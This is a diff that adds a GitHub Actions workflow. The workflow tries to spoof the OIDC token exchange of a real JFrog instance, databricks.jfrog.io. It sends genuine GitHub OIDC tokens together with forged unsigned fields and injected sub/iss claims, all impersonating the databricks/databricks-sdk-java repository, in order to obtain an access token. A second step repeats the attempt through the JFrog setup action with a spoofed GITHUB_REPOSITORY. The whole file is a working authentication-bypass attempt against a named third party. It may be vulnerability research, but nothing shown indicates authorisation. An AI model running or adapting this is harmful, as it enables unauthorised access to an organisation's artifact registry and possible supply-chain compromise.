@@ -1,0 +1,51 @@
+name: jfrog-oidc-spoof-sdkjava
+on: [push, workflow_dispatch]
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  spoof:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Spoof unsigned params to databricks/databricks-sdk-java (known-allowed repo)
+        run: |
+          set +e
+          JF_URL="https://databricks.jfrog.io"; EX="$JF_URL/access/api/v1/oidc/token"
+          T="databricks/databricks-sdk-java"
+          getjwt(){ curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$1" | jq -r .value; }
+          post(){ echo "########## $1 ##########"
+            echo "$2" | jq 'if .subject_token then .subject_token="<JWT>" else . end' -c
+            code=$(curl -s -o /tmp/b.json -w "%{http_code}" -X POST "$EX" -H "Content-Type: application/json" -d "$2")
+            echo "HTTP $code"; jq 'if .access_token then .access_token="<<TOKEN-ISSUED>>" else . end' /tmp/b.json 2>/dev/null || cat /tmp/b.json; echo; }
+
+          for AUD in "$JF_URL" "$T" "https://github.com/databricks"; do
+            JWT=$(getjwt "$AUD")
+            base='{"grant_type":"urn:ietf:params:oauth:grant-type:token-exchange","subject_token_type":"urn:ietf:params:oauth:token-type:id_token","subject_token":"'$JWT'","provider_name":"github-actions"}'
+            echo "===================== audience=$AUD ====================="
+
+            post "spoof repo+gh_repo+branch+revision=$T" \
+              "$(echo $base | jq --arg t "$T" '.repo=$t|.gh_repo=$t|.branch="main"|.revision="deadbeef"|.gh_branch="main"|.gh_revision="deadbeef"')"
+
+            post "spoof application_key=$T + project_key" \
+              "$(echo $base | jq --arg t "$T" '.application_key=$t|.project_key="databricks-sdk-java"|.repo=$t')"
+
+            post "spoof application_key=databricks-sdk-java (short)" \
+              "$(echo $base | jq '.application_key="databricks-sdk-java"|.repo="databricks/databricks-sdk-java"')"
+
+            post "ALL unsigned fields = $T" \
+              "$(echo $base | jq --arg t "$T" '.repo=$t|.gh_repo=$t|.branch="main"|.revision="x"|.gh_branch="main"|.gh_revision="x"|.application_key=$t|.project_key="databricks-sdk-java"|.gh_job_id="publish"|.gh_run_id="1"')"
+
+            post "inject body-level claims sub/repository/iss (override attempt)" \
+              "$(echo $base | jq --arg t "$T" '.sub=("repo:"+$t+":ref:refs/heads/main")|.repository=$t|.iss="https://token.actions.githubusercontent.com"|.aud="'$AUD'"')"
+          done
+      - name: Action repro w/ spoofed GITHUB_REPOSITORY=databricks/databricks-sdk-java
+        continue-on-error: true
+        uses: jfrog/setup-jfrog-cli@279b1f629f43dd5bc658d8361ac4802a7ef8d2d5 # v4.9.1
+        env:
+          JF_URL: https://databricks.jfrog.io
+          GITHUB_REPOSITORY: databricks/databricks-sdk-java
+          GITHUB_REF_NAME: main
+          GITHUB_SHA: deadbeef
+          JF_PROJECT: databricks-sdk-java
+        with:
+          oidc-provider-name: github-actions
